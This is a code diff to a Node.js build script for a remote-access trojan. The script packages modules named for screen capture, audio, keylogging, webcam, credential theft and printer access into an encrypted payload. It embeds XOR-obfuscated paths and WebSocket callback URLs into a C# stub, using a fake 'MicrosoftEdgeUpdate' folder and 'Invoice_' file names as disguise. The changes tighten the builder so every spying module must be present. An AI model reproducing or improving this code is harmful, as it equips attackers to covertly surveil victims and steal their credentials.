@@ -10,27 +10,36 @@ cfg.drop_dir = cfg.drop_dir || 'MicrosoftEdgeUpdate';
 cfg.exe_prefix = cfg.exe_prefix || 'Invoice_';
 
 if (!/^[^\\/:]+$/.test(cfg.drop_dir)) throw new Error('drop_dir must be a bare folder name, got: ' + cfg.drop_dir);
-if (!fs.existsSync('stub.cs')) throw new Error('stub.cs missing');
-if (!fs.existsSync('app.manifest')) throw new Error('app.manifest missing');
-if (!fs.existsSync('node.exe')) throw new Error('node.exe missing');
-if (!fs.existsSync('wsc.js')) throw new Error('wsc.js missing');
+for (const f of ['stub.cs', 'app.manifest', 'node.exe', 'wsc.js'])
+  if (!fs.existsSync(f)) throw new Error(f + ' missing');
 
-/* ---- resolve hosts: explicit config first, then every local address ---- */
+const stub = fs.readFileSync('stub.cs', 'utf8');
+for (const tag of ['MKO', 'KEYHERE', 'DIRHERE', 'EXEHERE', 'SCRHERE', 'WSURL', 'WSL'])
+  if (!stub.includes(tag)) throw new Error('stub.cs is missing placeholder ' + tag + ' - you are on an old stub');
+
+/* ---- hosts ---- */
+const live = NET.all().map((o) => o.ip);
+const prim = NET.primary();
+if (cfg.host && !['auto', '127.0.0.1', 'localhost'].includes(cfg.host) && !live.includes(cfg.host)) {
+  process.stderr.write('config host ' + cfg.host + ' is not a local iface -> using ' + prim + '\n');
+  cfg.host = prim;
+  try { fs.writeFileSync('config.json', JSON.stringify(cfg, null, 2)); } catch {}
+}
 const hosts = [];
 if (cfg.host && !['auto', '127.0.0.1', 'localhost'].includes(cfg.host)) hosts.push(cfg.host);
-hosts.push(NET.primary());
-for (const o of NET.all()) hosts.push(o.ip);
+hosts.push(prim);
+for (const ip of live) hosts.push(ip);
 const uniq = [...new Set(hosts.filter(Boolean))];
 if (!uniq.length) uniq.push('127.0.0.1');
 
 const urls = uniq.map((h) => 'ws://' + h + ':' + cfg.port + '/agent');
 process.stderr.write('hosts: ' + uniq.join(', ') + '\n');
-if (uniq.length === 1 && uniq[0] === '127.0.0.1')
-  process.stderr.write('warning: only loopback - targets on other machines cannot reach it\n');
+if (uniq.every((h) => h === '127.0.0.1'))
+  throw new Error('only loopback detected - no LAN address to bake in');
 
 const files = ['agent.js', 'wsc.js', 'screen.js', 'audio.js', 'keys.js', 'cam.js',
   'input.js', 'creds.js', 'printer.js'].filter(fs.existsSync);
-if (files.length < 5) throw new Error('too few modules found, check your working directory');
+if (files.length < 9) throw new Error('only ' + files.length + '/9 modules found, run from the project root');
 
 files.unshift('node.exe');
 if (fs.existsSync('ffmpeg.exe')) files.push('ffmpeg.exe');
@@ -61,20 +70,18 @@ const mac = crypto.createHmac('sha256', sub('m')).update(ct).digest();
 }
 
 fs.writeFileSync('payload.bin', Buffer.concat([iv, mac, ct]));
+fs.writeFileSync('build.json', JSON.stringify({ mk: mk.toString('hex'), urls, files,
+  size: raw.length, at: new Date().toISOString() }, null, 2));
 
 const bx = (s, k) => [...Buffer.from(s, 'utf8')].map((b) => '0x' + (b ^ k).toString(16).padStart(2, '0')).join(',');
-let src = fs.readFileSync('stub.cs', 'utf8');
-if (!src.includes('MKO')) throw new Error('stub.cs is the OLD version - it has no MKO field');
-
+let src = stub;
 for (const [tag, val] of [
   ['KEYHERE', [...mk].map((b) => '0x' + (b ^ 0xA5).toString(16).padStart(2, '0')).join(',')],
   ['DIRHERE', bx(cfg.drop_dir, 0x5c)],
   ['EXEHERE', bx(cfg.node_name, 0x5c)],
   ['SCRHERE', bx('agent.js', 0x5c)],
   ['WSURL', urls.join(',')]
-]) {
-  if (!src.includes(tag)) throw new Error('stub.cs is missing placeholder ' + tag);
-  src = src.split(tag).join(val);
-}
+]) src = src.split(tag).join(val);
+
 fs.writeFileSync('stub.build.cs', src);
-process.stderr.write('stub.build.cs written -> ' + urls[0] + '\n');
+process.stderr.write('OK -> baked ' + urls.length + ' url(s), primary ' + urls[0] + '\n');
